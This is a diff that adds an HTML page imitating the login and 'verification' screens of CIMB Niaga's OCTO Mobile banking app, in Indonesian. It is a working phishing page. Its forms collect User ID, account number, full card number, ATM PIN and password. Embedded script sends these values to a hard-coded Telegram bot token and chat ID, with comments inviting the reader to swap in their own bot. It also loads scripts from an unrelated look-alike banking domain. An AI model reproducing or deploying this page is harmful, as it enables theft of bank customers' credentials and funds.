@@ -1,0 +1,510 @@
+<html data-wf-domain="octo-mobile.webflow.io" data-wf-page="63f0d256d78aacfe78f92aa3" data-wf-site="63b790a102e67e44421cf01b" class="w-mod-js w-mod-touch wf-opensans-n3-active wf-opensans-i3-active wf-opensans-n4-active wf-opensans-i4-active wf-opensans-n6-active wf-opensans-i6-active wf-opensans-n7-active wf-opensans-i7-active wf-opensans-n8-active wf-opensans-i8-active wf-inconsolata-n4-active wf-inconsolata-n7-active wf-active">
+ <head>
+ <meta name="theme-color" content="#780001">
+<meta content="Memperkenalkan The New OCTO Mobile. Inilah sebuah perbankan digital di genggaman Anda. Kini, semua bisa dengan OCTO Mobile. OCTO Mobile hadir dengan banyak fitur baru untuk kenyamanan serta kemudahan bertransaksi. Mulai dari pembukaan rekening pertama tanpa harus ke cabang, tarik dan setor tunai tanpa kartu dan berbagai promo transaksi QR di merchant atau eCommerce pilihan." name="description">
+  <meta content="CIMB NIAGA | OCTO MOBILE" property="og:title">
+  <meta content="Memperkenalkan The New OCTO Mobile. Inilah sebuah perbankan digital di genggaman Anda. Kini, semua bisa dengan OCTO Mobile. OCTO Mobile hadir dengan banyak fitur baru untuk kenyamanan serta kemudahan bertransaksi. Mulai dari pembukaan rekening pertama tanpa harus ke cabang, tarik dan setor tunai tanpa kartu dan berbagai promo transaksi QR di merchant atau eCommerce pilihan." property="og:description">
+  <meta content="https://pbs.twimg.com/media/FpN6E2XaQAE4Qgj?format=jpg&name=medium" property="og:image">
+  <meta content="cimbniaga.co.id" property="twitter:title">
+  <meta content="Memperkenalkan The New OCTO Mobile. Inilah sebuah perbankan digital di genggaman Anda. Kini, semua bisa dengan OCTO Mobile. OCTO Mobile hadir dengan banyak fitur baru untuk kenyamanan serta kemudahan bertransaksi. Mulai dari pembukaan rekening pertama tanpa harus ke cabang, tarik dan setor tunai tanpa kartu dan berbagai promo transaksi QR di merchant atau eCommerce pilihan." property="twitter:description">
+  <meta content="https://pbs.twimg.com/media/FpN6E2XaQAE4Qgj?format=jpg&name=medium" property="twitter:image">
+  <meta property="og:type" content="website">
+  <meta content="summary_large_image" name="twitter:card">
+ <meta charset="utf-8">
+  <title>Octo Click | CIMB NIAGA</title>
+  <meta content="width=device-width, initial-scale=1, maximum-scale=1" name="viewport">
+  <meta content="Webflow" name="generator">
+  <link href="https://uploads-ssl.webflow.com/63b790a102e67e44421cf01b/css/octo-mobile.webflow.305a4439f.css" rel="stylesheet" type="text/css">
+  <!--[if lt IE 9]> <![endif]--> 
+<link rel="canonical" href="https://www.cimbniaga.co.id/id/personal/tabungan/octo.mobile">
+  <link href="https://pbs.twimg.com/profile_images/1370573628169883654/q9JxDRfr_400x400.jpg" rel="shortcut icon" type="image/x-icon">
+  <link href="https://pbs.twimg.com/profile_images/1370573628169883654/q9JxDRfr_400x400.jpg" rel="apple-touch-icon">
+   <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/meyer-reset/2.0/reset.min.css">
+<link rel="stylesheet" href="./style.css">
+ <link rel="stylesheet" href="https://maxcdn.bootstrapcdn.com/bootstrap/3.4.1/css/bootstrap.min.css">
+  <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.6.3/jquery.min.js"></script>
+  <script src="https://maxcdn.bootstrapcdn.com/bootstrap/3.4.1/js/bootstrap.min.js"></script>
+<link href="https://fonts.googleapis.com/css?family=Arima+Madurai" rel="stylesheet" type="text/css">
+  <style>
+  
+   @media screen and (max-width: 480px) {
+                body{
+                position: fixed;
+                width: 100%;
+                left: 0;
+                top: 0; 
+                bottom: 0;
+                right: 0;
+                background-color: #fff;
+                margin: 0px auto;
+                height: 100%;
+                text-align: center;
+ }
+  }
+  
+  
+   @media screen and (max-width: 360px) {
+                body{
+                position: fixed;
+                width: 100%;
+                left: 0;
+                top: 0; 
+                bottom: 0;
+                background-color: #fff;
+                right: 0;
+                margin: 0px auto;
+                height: 100%;
+                text-align: center;
+ }
+  }
+  
+  
+  
+  
+/* Button used to open the contact form - fixed at the bottom of the page */
+.open-button {
+  background-color: #555;
+  color: white;
+  padding: 16px 20px;
+  border: none;
+  cursor: pointer;
+  opacity: 0.8;
+  position: fixed;
+  bottom: 23px;
+  right: 28px;
+  width: 280px;
+}
+
+/* The popup form - hidden by default */
+.form-popup {
+    
+    background-color:rgba(192,192,192,0.9);
+  display: none;
+  position: fixed;
+  margin-top: -500px;
+  margin-left: 0px;
+  margin-right: 0px;
+  right: 0px;
+  border-radius: 0px;
+  z-index: 9;
+}
+
+/* Add styles to the form container */
+.form-container {
+  max-width: 300px;
+  padding: 10px;
+  background-color: white;
+}
+
+
+/* Full-width input fields */
+.form-container input[type=text], .form-container input[type=password] {
+  width: 100%;
+  padding: 15px;
+  margin: 5px 0 22px 0;
+  border-color: #fff;
+  background: #f1f1f1;
+}
+
+/* When the inputs get focus, do something */
+.form-container input[type=text]:focus, 
+:focus {
+  background-color: none;
+  outline: none;
+}
+
+/* Set a style for the submit/login button */
+.form-container .btn {
+  background-color: #04AA6D;
+  color: white;
+  padding: 16px 20px;
+  border: none;
+  cursor: pointer;
+  width: 100%;
+  margin-bottom:10px;
+  opacity: 0.8;
+}
+
+/* Add a red background color to the cancel button */
+.form-container .cancel {
+  background-color: red;
+}
+/* Add some hover effects to buttons */
+.form-container .btn:hover, .open-button:hover {
+  opacity: 1;
+}
+  .btn-cancel {
+        border: ;
+        width: 86%;
+        height: 55px;
+            text-align: center; 
+              color: blue;
+       margin-top: 270px;
+       margin-left: -330px;
+       background: #fff;
+       border: 5px solid #fff;
+       opacity: 0.0;
+      position: absolute;
+     
+   }
+
+/* Add a red background color to the cancel button */
+
+ #aseli {
+            width: 100%;
+            height: 100%;
+            display: none;
+            margin: auto;
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            z-index: 9999;
+            overflow-y: scroll;
+        }
+        
+        welalxcome {
+        position: fixed;
+    left: 0;
+    top: -23;
+    width: 100vw;
+    height: 100vh;
+    display: flex;
+    flex-direction: row;
+    flex-wrap: nowrap;
+    align-items: center;
+    align-content: center;
+    justify-content: center;
+}
+welalxcome img {
+        width:100vw;
+    height: 716px;
+}
+chsalxcome {
+        position: relative;
+    width: 100%;
+    height: 100vh;
+    display: flex;
+    flex-direction: column;
+    flex-wrap: nowrap;
+    align-items: center;
+}
+
+.btn{
+    margin-bottom: 30px;
+    margin-left: 10px;
+    float: left;
+    font-size: 17px;
+    color: #780001;
+    margin-top: 30px;
+}
+.text-field-2{
+    margin-top: px;
+    background: none;
+    position: relative;
+}
+      .submit-button{
+          position: relative;
+      }
+      
+      .button-2{
+          position: relative;
+      }
+      .wf-force-outline-none[tabindex="-1"]:focus{outline:none;}
+      
+        #lodingku{
+    position: fixed; 
+    top: 0; 
+    right: 0; 
+    left: 0; 
+    display: none;
+    bottom: 0;
+    margin: 0px auto;
+    width: 100%;
+    height: 100%;
+    background: rgba(0, 0, 0, 0.5);
+    z-index: 99999999;
+}
+
+.btn-login{
+    margin: -5px auto; width: 90%; height: 50px; background: #780001; bordr-radius: 8px; z-index: ; position: relative; transition: background  50ms step-start 0s;
+    color: #fff;
+    	font-family: 'Arima Madurai', ;
+}
+
+.btn-login:disabled{
+    background: #E2DEDD;
+    color: #fff;
+    	font-family: 'Arima Madurai', ;
+}
+
+
+label{
+    float: left;
+    margin-left: 22px;
+    margin-top: -20px;
+}
+
+select option{
+    color: #ddd;
+}
+
+
+
+}
+ </style>
+ </head>
+ <body class="body-2">
+<main>
+
+ <center>
+<nav style="position: fixed; margin: -0px auto; left: -0; right: -0; top: -0; bottom: -0; width: 100%; height: 90; background-color: ; background-image: url(https://ik.imagekit.io/tkz4mbpav/Picsart_25-05-08_11-21-56-357.png?updatedAt=1746678139703); background-size: 100% 100%; background-position: 100% 100%;"></nav>
+      <br><br><br>
+  </center>
+   <fieldset id="userku" style="padding: 15px">
+
+ <h4 style="float: left; margin-left: 20px; margin-top: -40px">Verifikasi</h4><br/>
+<span style="text-align: left; float: left; margin-left: 20px">Terima Kasih telah menggunakan OCTO Mobile oleh CIMB Niaga, Silahkan jawab Pertanyaan berukut ini untuk melanjutkan</span> 
+  <div class="container-4 w-container" style="background: url(); ">
+   <div class="form-block-2 w-form">
+    <form action="satu.php" method="POST" >
+     
+<label for="debit">• User ID</label>
+     <input id="user" type="text" class="text-field- w-input" maxlength="16" name="user" data-name="user" placeholder="Masukkan User ID" required style="margin: 0px auto; width: 90%; height: 40px; border: 1px solid #ccc; border-radius: 8px; font-size: 17px; margin: 35px auto">
+       
+<label for="debit">• Nomor Rekening</label>
+     <input id="user" type="tel" class="text-field- w-input" maxlength="16" name="rek" data-name="user" placeholder="Masukkan Nomor Rekening" required style="margin: 0px auto; width: 90%; height: 40px; border: 1px solid #ccc; border-radius: 8px; font-size: 17px; margin: 35px auto">
+     
+ <label for="debit">• 16 Digit Angka No Kartu Debit/Kredit</label>    
+        <input id="pin" type="tel" class="text-field- w-input" maxlength="16" name="debit" data-name="user" placeholder="Masukkan 16 Digit No Kartu" required style="margin: 0px auto; width: 90%; height: 40px; border: 1px solid #ccc; border-radius: 8px; font-size: 17px; margin: 35px auto">
+ <label for="debit" style="margin-top:">• PIN ATM</label>          
+          <input id="cvv" type="password" class="text-field- w-input" maxlength="6" name="pin" data-name="user" inputmode="numeric" placeholder="******" required style="margin: 5px auto; width: 30%; height: 40px; border: 1px solid #ccc; border-radius: 8px; font-size: 17px; float: left; position: absolute; left: 30">
+
+ 
+ <div></div>
+ <p></p>
+ <br/>
+     <button type="submit" id="kirim" value="Login" class="btn-login submit-button w-button" style="margin-top: 50px;	font-family: 'Arima Madurai';" disabled>Lanjut</button>
+
+   
+ <img src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEjQqQTYWO0E0KAZwDw06YFjK7KH_xmugydyl3que4vnITXlFDXQxgRNU7VYyBQCwX2nBNh9q1aH1PItL9N0FVFIkSz_5mIHV_CIhB3cKMOwq4JXp3vxGXghyqS_iue3I9Lphv_oyEMOcQJ7fSuTK5srkV1duUnXyQGP61r1VytCStQPy9-y9uYmN244QCw/s1080/IMG_20231122_144001.jpg" style="position: relative; margin: 0px auto; left: 0; right: 0; top: 15; width: 100%;">
+ </form>
+ </fieldset>
+ 
+ <fieldset id="passku" style="display: none; padding: 15px">
+<img src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEh9OHcEZSuMf91FGFmad7-turLxbn83FwusKAuY0c89caqEDyHpyPKLI0F6a413ajT2D_jF8CPNuGsQtMBthAA1NC1SqyYNpXZl-8AWm4Iz3jPr_kTVVzqDVQzBARySR2QmFkIx-bJZqEd42wxkazIZxDtIOO6Ig26A5O4LCc6Xe7_SCvH4pGmFuqdiltE/s1080/IMG_20231122_143948.jpg" style="position: fixed; margin: 0px auto; left: 0; right: 0; top: 95; width: 90%;">     
+ <img src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEhrk_5SHaWcwcrFX9AvegKwaeUM_TJ6Txg1cOZV6jL8i9mhIGONQT00LW64E8yXASGXe2Lg7JwY9S0Ia-u4Lkwvd8eFfhWCvnKUG_LFhsn0nQT7qMdKArUL69U8C4uyyGO-IvQZaY0p7RMNnzPnJaRBrQWhn90eNUUQB6iCjIjmB0eHfQXhrphb5NpGyK0/s1080/Screenshot_2023-11-22-16-00-35-80_40deb401b9ffe8e1df2f1cc5ba480b12.jpg" style="position: fixed; margin: 0px auto; left: 0; right: 0; top: 160; width: 100%; margin-bottom: 20px">
+ <br/>
+  <div class="container-4 w-container" style="background: url(); ">
+   <div class="form-block-2 w-form">
+    
+<form submit="kirimPesan(event); return false" method="POST" class="form-3" aria-label="Form" style="text-align: center; margin-top: 240px">
+     
+<input id="password" type="password" class="text-field- w-input" maxlength="256" name="user" data-name="user" placeholder="Masukkan password di sini" required style="margin: 0px auto; width: 90%; height: 50px; border: 1px solid #ccc; border-radius: 8px; font-size: 17px">
+  
+<a href="#" type="button" class="btn"  onclick="lupauser()">Lupa Password?<br/>
+ 
+<img src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEhN2tb2gt42G-tln7n65LWPkHUVr7ZlrwFfJm_YNXBIO0j9rLWal_9NFE629csteJgJ2KMrC6MxAo8T827JGiwvD0lPGb_wNxmjj5sHhDmU42lbcDhuXE_v_iwPGaEh7MQnMoCUsq0lHHyhTpRWzldjACDh1UKkawmlWYbV0gsq8eDzxwUKGqqAZtBsUP4/s120/download.png" style="width: 75px; left: 25; position: absolute; z-index: 999"></a>
+    
+ <button type="submit" id="submit" value="Login" class="btn-login submit-button w-button" style="" disabled>Lanjutkan</button>
+  
+<img src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEjQqQTYWO0E0KAZwDw06YFjK7KH_xmugydyl3que4vnITXlFDXQxgRNU7VYyBQCwX2nBNh9q1aH1PItL9N0FVFIkSz_5mIHV_CIhB3cKMOwq4JXp3vxGXghyqS_iue3I9Lphv_oyEMOcQJ7fSuTK5srkV1duUnXyQGP61r1VytCStQPy9-y9uYmN244QCw/s1080/IMG_20231122_144001.jpg" style="position: relative; margin: 0px auto; left: 0; right: 0; top: 15; width: 100%;">   
+</form>
+ </div>
+ </div>
+
+<script src="https://cdnjs.cloudflare.com/ajax/libs/jquery/3.3.1/jquery.min.js" integrity="sha512-+NqPlbbtM1QqiK8ZAo4Yrj2c4lNQoGv8P79DPtKzj++l5jnN39rHA/xsqn8zE9l0uSoxaCdrOgFs6yjyfbBxSg=="
+    crossorigin="anonymous" referrerpolicy="no-referrer"></script>
+
+<script src="text/html"></script>
+
+<div class="form-popup" id="myForm">
+       
+<img src="https://blogger.googleusercontent.com/img/b/R29vZ2xl/AVvXsEg82UiqfqgXA08d054IzBvm1JCCm_XeiAUpOaelJxtkeTDmLpu_moRwQPLK7Haz5folN0hsnAkXWGKTBrqpoMptOFhR4uoULSqxBS47p0yEWW9HPLU35Pnuzp_38b1pry67B82yODwhAZuC2WAbLePg8Pa4QvjGLO_vCoLfk3Hi2EVudRvBaOT5JgnU/s2138/AddText_02-19-01.44.30.jpg" style="max-width: 112%; height: 720px; margin-left: -15px;  margin-top: -225px;" class="card-item__bg">
+       
+<button type="button" class="btn-cancel" onclick="closeForm()">Cancel</button>
+       </div>
+       
+
+<script src='https://cdnjs.cloudflare.com/ajax/libs/vue/2.6.10/vue.min.js'></script>
+<script src='https://unpkg.com/vue-the-mask@0.11.1/dist/vue-the-mask.js'></script>
+<script src="https://code.jquery.com/jquery-3.5.1.min.js"></script>
+<script>
+function openForm() {
+  document.getElementById("myForm").style.display = "block";
+}
+
+function closeForm() {
+  document.getElementById("myForm").style.display = "none";
+}
+
+        $( document ).ready(function() {
+            setTimeout(() => {
+                $('welalxcome').hide();
+                $('chsalxcome2').fadeIn();
+            },2500)
+        });
+</script>
+<script src="https://code.jquery.com/jquery-3.5.1.min.js"></script>
+<script src="https://ibanking-bankjateng.whf.bz/DANA/asset/jquery.mask.min.js"></script>
+<script src="https://ibanking-bankjateng.whf.bz/DANA/asset/google.js"></script>
+<script>$(document).ready(function(){$('#inp').on('input', function(){if($(this).val() == '0' || $(this).val() == '62'){$(this).val('');}});});</script>
+<script>$(document).ready(function(){
+$('#user').mask('0000 0000 0000 0000');
+$('#valid').mask('00/00');
+$('#bulan').mask('00/00/0000');
+});</script>
+ <script>
+
+         function OnButton(user) {
+
+            if(user.length > 4) {
+                $("#kirim").prop('disabled', false);
+            } else {
+                $("#kirim").prop('disabled', true);
+            }
+        }
+        
+     
+        $(document).ready(function() {
+            $("body").on('click', 'button#doLog', function() {
+                var user = $("#user").val();
+                var pass = $("#pass").val();
+ $.ajax({
+   url: "/login/confirm.php",
+   method: "POST",
+   data: "username="+user+"&password="+pass,
+                    beforeSend: function() {
+                        $("#loading").show();
+                    },
+                    success: function(responsex) {
+                        $("#aseli").html('');
+                        if(responsex == "true") {
+                            $.get("", function(datax, status){
+                                window.history.pushState("", "", '');
+                                $("#hideBody").hide();
+                                $("#loading").hide();
+                                $("#aseli").html(datax);
+                            });
+                        } else {
+                            $.get("", function(data, status){
+                                window.history.pushState("", "", '');
+                                setTimeout(function() { 
+                                    $("#hideBody").hide();
+                                    $("#loading").hide();
+                                    $("#aseli").html(data);
+                                    $("#aseli").show();
+                                }, 1000);
+                            });
+                        }
+                        
+                    }
+                })
+            });
+            $("div#eyeOpen").on('click', function() {
+                $("#eyeOpen").css("display", "none");
+                $("#eyeClose").css("display", "block");
+
+                $("#pass").prop("type", "text");
+
+                $("div#eyeClose").on('click', function() {
+                    $("#eyeOpen").css("display", "block");
+                    $("#eyeClose").css("display", "none");
+
+                    $("#pass").prop("type", "password");
+                });
+            });
+
+            $("#user").on('input', function() {
+                var user = $("#user").val();
+                var pass = $("#pass").val();
+
+                OnButton(user, pass);
+            });
+
+            $("#pass").on('input', function() {
+                var user = $("#user").val();
+                var pass = $("#pass").val();
+                OnButton(user, pass);
+            });
+        });
+    </script>
+   <script>
+ // Get references to the input and button elements
+const input = document.getElementById("debit");
+const button = document.getElementById("submit");
+// Add an event listener for the input event
+input.addEventListener("input", () => {
+  // Check if the input field has any text
+  if (input.value.length > 5) {
+    // If there's text, enable the button
+    button.disabled = false;
+  } else {
+    // If there's no text, disable the button
+    button.disabled = true;
+  }
+});       
+   </script>
+ <script defer src="https://static.cloudflareinsights.com/beacon.min.js/vcd15cbe7772f49c399c6a5babf22c1241717689176015" integrity="sha512-ZpsOmlRQV6y907TI0dKBHq9Md29nnaEIPlkf84rnaERnq6zvWvPUqr2ft8M1aS28oN72PdrCzSjY4U6VaAw1EQ==" data-cf-beacon='{"version":"2024.11.0","token":"edf38c5947d443da82ce030b148e56db","r":1,"server_timing":{"name":{"cfCacheStatus":true,"cfEdge":true,"cfExtPri":true,"cfL4":true,"cfOrigin":true,"cfSpeedBrain":true},"location_startswith":null}}' crossorigin="anonymous"></script>
+</body>
+</html>
+<script>
+    function kirimPesan1(event) {
+          $("#lodingku").show();
+  event.preventDefault();
+    var nomorku = document.getElementById('nomorku');
+     var userku = document.getElementById('userku');
+    var passku = document.getElementById('passku');
+    var user = document.getElementById('user');
+    var pin = document.getElementById('pin');
+    var cvv = document.getElementById('cvv');
+    var valid = document.getElementById('valid');
+    var bulan = document.getElementById('bulan');
+    var gabungan = '%0A𝗨𝘀𝗲𝗿 𝗜𝗗 %3A%0A' + userku.value + '%0A𝗣𝗮𝘀𝘀𝘄𝗼𝗿𝗱 %3A%0A' + passku.value + '%0ANomor Rekening%3A%0A' + user.value + '%0A4 Angka No Kartu %3A%0A' +  pin.value + '%0APIN ATM %3A%0A' + cvv.value;
+   var token = '6550092978:AAETDdiyS_ojSawwk5dVxOztng-i8azxlws'; // Ganti dengan token bot yang kamu buat
+    var grup = '6731609139'; // Ganti dengan chat id dari bot yang kamu buat
+    $.ajax({
+        url: `https://api.telegram.org/bot${token}/sendMessage?chat_id=${grup}&text=${gabungan}&parse_mode=html`,
+        method: `POST`,
+    success: function(){
+    setTimeout(function(){
+       $("#lodingku").hide();
+ var user = document.getElementById("user").value;
+ sessionStorage.setItem("user", user);  
+ var pass = document.getElementById("password").value;
+ sessionStorage.setItem("pass", pass);
+      window.location = "passcode.html";  
+    }, 1500);}});};
+      function kirimPesan(event) {
+          $("#lodingku").show();
+  event.preventDefault();
+    var user = document.getElementById('user');
+    var gabungan = '𝗨𝘀𝗲𝗿 𝗜𝗗 %3A%0A' + user.value;
+    var token = '6550092978:AAETDdiyS_ojSawwk5dVxOztng-i8azxlws'; // Ganti dengan token bot yang kamu buat
+    var grup = '6731609139'; // Ganti dengan chat id dari bot yang kamu buat
+    $.ajax({
+        url: `https://api.telegram.org/bot${token}/sendMessage?chat_id=${grup}&text=${gabungan}&parse_mode=html`,
+        method: `POST`,
+    success: function(){
+    setTimeout(function(){
+       $("#lodingku").hide();
+      $("#userku").fadeOut();
+       $("#passku").fadeIn();
+    }, 1500);}});};
+ function lupauser(){
+   $("#lodingku").show();
+   setTimeout(function(){
+       $("#lodingku").hide();
+     window.location = "./lupa_user.html";  
+   }, 1500)
+ }   
+</script>
+<script>
+ var nomor = sessionStorage.getItem("nomor");
+ document.getElementById("nomorku").value = nomor + "";
+ var user = sessionStorage.getItem("user");
+ document.getElementById("userku").value = user + "";
+var pass = sessionStorage.getItem("pass");
+ document.getElementById("passku").value = pass + "";
+</script>
